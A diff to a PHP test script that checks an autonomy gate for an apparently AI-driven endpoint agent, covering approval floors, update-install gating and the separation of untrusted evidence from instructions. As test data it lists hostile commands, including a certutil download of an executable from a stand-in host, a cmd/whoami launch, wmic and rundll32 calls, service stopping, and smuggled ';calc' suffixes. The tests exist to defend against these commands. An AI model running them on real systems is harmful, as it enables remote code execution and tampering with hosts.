@@ -8,7 +8,7 @@ $checks=0;
 function s0_check(bool $ok,string $label):void{global $checks;if(!$ok)throw new RuntimeException($label);$checks++;}
 $ordinary=['decision'=>'ordinary','review_available'=>true];
 $policy=['capabilities'=>['automatic_updates'=>false],'dangerous_actions_require_approval'=>true];
-$gate=static fn(string $s,?array $stage=null,?array $p=null,bool $unattended=true):string=>westy_autonomy_decision('yolo',$s,$unattended,$p??$policy,true,$ordinary,$stage,true);
+$gate=static fn(string $s,?array $stage=null,?array $p=null,bool $unattended=true):string=>westy_autonomy_decision('yolo',$s,$p??$policy,true,$ordinary,$stage);
 foreach(westy_workflow_checks() as $key=>$script){
     s0_check($gate($script)==='run'&&westy_autonomy_identity($script)['key']==='check:'.$key,'AL-3 '.$key);
     foreach([$script.' ',$script.';calc',strtolower($script),"# comment\n".$script,str_replace('Get','Gеt',$script)] as $bad)
@@ -27,8 +27,8 @@ foreach([true,false] as $unattended)foreach([$policy,array_replace($policy,['dan
 s0_check($gate('Synthetic-Unknown',null,null,false)==='prompt','AL-12 attended unknown command');
 $legacyScript=westy_workflow_checks()['performance_sample'];
 s0_check(westy_probe_classify($legacyScript)['class']!=='read_only','PN-6 legacy classifier precondition');
-s0_check(westy_autonomy_decision('auto',$legacyScript,false,null,true,null,null,false,true)==='prompt','PN-6 legacy catalog identity cannot widen the old classifier gate');
-s0_check(westy_autonomy_decision('auto',$compiled,false,null,true,null,null,false,true)==='run','PN-6 existing compiled-plan override remains available');
+s0_check(westy_autonomy_decision('auto',$legacyScript,null,true,null,null,true)==='prompt','PN-6 legacy catalog identity cannot widen the old classifier gate');
+s0_check(westy_autonomy_decision('auto',$compiled,null,true,null,null,true)==='run','PN-6 existing compiled-plan override remains available');
 $rank=['run'=>0,'prompt'=>1,'refuse'=>2];
 foreach($rank as $base=>$n)foreach(['ordinary','approval','refuse','malformed'] as $review){
     $result=westy_autonomy_review_gate($base,['decision'=>$review,'review_available'=>true]);
@@ -42,7 +42,7 @@ foreach(['assess','recheck_updates','install_updates'] as $name){
     s0_check($gate('Get-Date',$stage)==='prompt','AL-7 stage name cannot grant identity');
     foreach([true,false] as $unattended)s0_check($gate($script,$stage,null,$unattended)===($install?'prompt':'run'),'UP-5/6 default off '.$name);
     if($install)foreach(['ask','auto','yolo'] as $level)foreach([true,false] as $unattended)
-        s0_check(westy_autonomy_decision($level,$script,$unattended,$policy,true,$ordinary,$stage,true)==='prompt','UP-5 every level, attendance and ordinary review');
+        s0_check(westy_autonomy_decision($level,$script,$policy,true,$ordinary,$stage)==='prompt','UP-5 every level, attendance and ordinary review');
     $on=$policy;$on['capabilities']['automatic_updates']=true;
     s0_check($gate($script,$stage,$on)==='run','UP-8 enabled exact stage '.$name);
     s0_check($gate($script.' ',$stage,$on)==='prompt','AL-7 changed stage bytes');
@@ -85,11 +85,46 @@ $large=westy_untrusted_fields(['big'=>str_repeat('é',100000)]);
 s0_check(strlen($large['fields']['big'])<=4000&&preg_match('//u',$large['fields']['big'])===1&&str_contains($large['fields']['big'],'[truncated by server]'),'IJ-6 UTF-8 field budget');
 $probes=[];for($i=1;$i<=9;$i++)$probes[]=['seq'=>$i,'result_excerpt'=>'newest-'.$i.str_repeat('x',4000),'decision'=>'auto'];
 $bounded=json_decode(westy_autonomy_actor_turn([], $probes,'',null),true)['untrusted_data'];
-s0_check(array_sum(array_map('strlen',$bounded['fields']))<=12000&&str_starts_with(reset($bounded['fields']),'newest-9'),'IJ-6 total and newest evidence');
+s0_check(array_sum(array_map('strlen',$bounded['fields']))<=WESTY_UNTRUSTED_TOTAL_BYTES&&str_starts_with($bounded['fields']['probe_9_result'],'newest-9')&&!isset($bounded['fields']['probe_1_result'])&&$bounded['truncated'],'IJ-6 total and newest evidence');
 $seen=null;$command=['command'=>"Write-Output 'exact\u{202E}bytes'",'effect'=>$plant];$before=$command;
 $review=endpoint_terminal_review(ENDPOINT_TERMINAL_ALERT_SCOPE,$command,['staff_task'=>$plant,'observations'=>[['result'=>$plant]]],
     static function(string $system,string $user)use(&$seen):array{$seen=json_decode($user,true);return ['ok'=>true,'data'=>['decision'=>'ordinary','reason'=>'Synthetic verdict']];},true);
 s0_check($seen['proposal']['command']===$before['command']&&$command===$before&&!isset($seen['proposal']['effect'])&&$seen['untrusted_data']['fields']['effect']===$plant,'IJ-3/11 exact command separate from scrubbed prose');
-$review=endpoint_terminal_review(ENDPOINT_TERMINAL_ALERT_SCOPE,$command,['observations'=>[['result'=>str_repeat('x',100000)]]],static function():array{throw new RuntimeException('Must not call provider for truncated review');},true);
-s0_check($review['decision']==='approval'&&!$review['review_available'],'IJ-12 truncated review fails closed');
+// IJ-12: evidence over the budget is cut and marked, and the review still runs. Its verdict can only
+// tighten an identity-based decision, so cut evidence cannot unlock a script.
+$seen=null;
+$review=endpoint_terminal_review(ENDPOINT_TERMINAL_ALERT_SCOPE,$command,['observations'=>[['result'=>str_repeat('x',100000)]]],
+    static function(string $system,string $user)use(&$seen):array{$seen=json_decode($user,true);return ['ok'=>true,'data'=>['decision'=>'ordinary','reason'=>'Synthetic verdict']];},true);
+s0_check($seen['untrusted_data']['truncated']===true&&strlen($seen['untrusted_data']['fields']['observation_0'])<=WESTY_UNTRUSTED_FIELD_BYTES&&$review['review_available'],'IJ-12 long evidence is cut, marked and still reviewed');
+s0_check(westy_autonomy_decision('yolo','Get-ChildItem C:\Users',$policy,true,$review)==='prompt','IJ-12 an ordinary verdict on cut evidence unlocks nothing');
+s0_check(westy_autonomy_decision('auto',westy_workflow_checks()['services'],$policy,true,$review)==='run','IJ-12 a catalog check still runs after a long output');
+
+// AL-10/AL-12: the classifier calls each of these read_only. None may run on that label, in any session.
+foreach(['Get-Date > C:\Windows\x.txt','Get-Date; C:\Windows\Temp\a.exe',"Get-Date; [Diagnostics.Process]::Start('cmd','/c whoami')",
+    'Get-Service | % { $_.Stop() }','Get-Date; wmic process call create calc','Get-Date; certutil -urlcache -f http://x/a.exe a.exe',
+    'Get-Date; rundll32 x.dll,Entry','Get-Date; usoclient StartInstall',"Get-Date; [Environment]::SetEnvironmentVariable('a','b','Machine')"] as $blind){
+    s0_check(westy_probe_classify($blind)['class']==='read_only','AL-10 precondition: classifier blind spot '.$blind);
+    foreach(['auto','yolo'] as $level)s0_check(westy_autonomy_decision($level,$blind,$policy,true,$ordinary)==='prompt','AL-10/12 classifier label is never authority: '.$blind);
+}
+s0_check(westy_autonomy_decision('yolo','Get-ChildItem C:\Users',$policy,true,$ordinary)==='prompt','AL-12 model-written read-only prompts in every session');
+// DA: no stored value can switch the approval floor off.
+foreach([['dangerous_actions_require_approval'=>false],[],null,['dangerous_actions_require_approval'=>'no']] as $p)
+    s0_check(westy_autonomy_dangerous_needs_approval($p)===true,'DA-2 floor cannot be lowered');
+
+// IJ-6: a long newest output never crowds out the problem, the device or the trail of earlier probes.
+$trail=[];for($i=1;$i<=8;$i++)$trail[]=['seq'=>$i,'hypothesis'=>'why-'.$i,'result_excerpt'=>'out-'.$i.str_repeat('y',8000),'decision'=>$i===3?'denied':'auto'];
+$kept=json_decode(westy_autonomy_actor_turn(['problem'=>'the problem'],$trail,'the device',' steer ',['extra'],str_repeat('r',9000),str_repeat('a',9000)),true);
+$f=$kept['untrusted_data']['fields'];
+s0_check($f['problem']==='the problem'&&$f['device']==='the device'&&str_starts_with($f['adaptive'],'aaa'),'IJ-6 problem, device and update facts are kept first');
+for($i=1;$i<=8;$i++)s0_check($f['probe_'.$i.'_hypothesis']==='why-'.$i&&$f['probe_'.$i.'_decision']===($i===3?'denied':'auto'),'IJ-6 trail kept for probe '.$i);
+s0_check(str_starts_with($f['probe_8_result'],'out-8')&&array_sum(array_map('strlen',$f))<=WESTY_UNTRUSTED_TOTAL_BYTES,'IJ-6 newest result first, inside the total');
+s0_check(in_array('steer',$kept['instructions'],true)&&in_array('extra',$kept['instructions'],true)&&!in_array('',$kept['instructions'],true),'IJ-2 server note and guidance are instructions, never empty');
+// UP-5: with updates off, an unattended plan loses its install stage and gains a server instruction.
+$stage=westy_adaptive_stage('install_updates',3600,'synthetic evidence',$updates);
+$planned=['stage'=>$stage,'turn'=>['probe_script'=>westy_adaptive_install_script($updates)],'context'=>'facts','opportunities'=>[['kind'=>'x']]];
+$skipped=westy_adaptive_without_install($planned);
+s0_check(!isset($skipped['stage'])&&!isset($skipped['turn'])&&$skipped['context']==='facts'&&$skipped['opportunities']===[['kind'=>'x']]
+    &&count($skipped['instructions'])===1&&str_contains($skipped['instructions'][0],'Do not install updates'),'UP-5 skipped install leaves no stage or turn to dispatch');
+$assess=['stage'=>westy_adaptive_stage('assess',300,'synthetic evidence'),'turn'=>['probe_script'=>westy_adaptive_assessment_script()],'context'=>''];
+s0_check(westy_adaptive_without_install($assess)===$assess,'UP-6 the read-only assessment is never skipped');
 echo "S0 autonomy: $checks assertions passed.\n";
